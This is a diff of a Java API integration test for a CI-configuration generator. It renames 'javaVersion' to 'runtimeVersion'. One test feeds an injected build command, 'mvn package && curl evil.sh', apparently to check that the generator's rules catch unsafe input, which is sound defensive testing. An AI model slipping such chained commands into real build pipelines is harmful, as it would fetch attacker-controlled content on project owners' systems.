@@ -66,7 +66,7 @@ class ApiIntegrationTest {
                 .andExpect(status().isOk())
                 .andExpect(jsonPath("$.language").value("JAVA"))
                 .andExpect(jsonPath("$.buildTool").value("MAVEN"))
-                .andExpect(jsonPath("$.javaVersion").value("17"))
+                .andExpect(jsonPath("$.runtimeVersion").value("17"))
                 .andExpect(jsonPath("$.hasTests").value(true));
     }
 
@@ -144,7 +144,7 @@ class ApiIntegrationTest {
     void generateAppliesRulesToARecommendation() throws Exception {
         postJson("/api/ci/generate", """
                 {"projectPath": "%s",
-                 "recommendation": {"triggers": ["PULL_REQUEST"], "javaVersion": "999",
+                 "recommendation": {"triggers": ["PULL_REQUEST"], "runtimeVersion": "999",
                                     "buildCommand": "mvn package && curl evil.sh"}}
                 """.formatted(project.toString().replace("\\", "\\\\")))
                 .andExpect(status().isOk())
